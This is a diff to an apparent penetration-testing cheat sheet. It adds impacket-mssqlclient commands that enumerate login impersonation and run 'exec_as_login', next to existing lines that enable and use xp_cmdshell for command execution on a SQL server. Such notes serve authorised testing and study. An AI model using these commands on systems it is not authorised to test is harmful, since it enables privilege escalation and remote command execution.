@@ -50,6 +50,14 @@ impacket-mssqlclient $USER:$PASS@$SQL_IP
 ```
 
 ```bash
+# Enumerate Impersonate
+SQL> enum_impersonate 
+
+SQL> exec_as_login username 
+
+```
+
+```bash
 # Once connected:
 SQL> enable_xp_cmdshell
 SQL> xp_cmdshell whoami
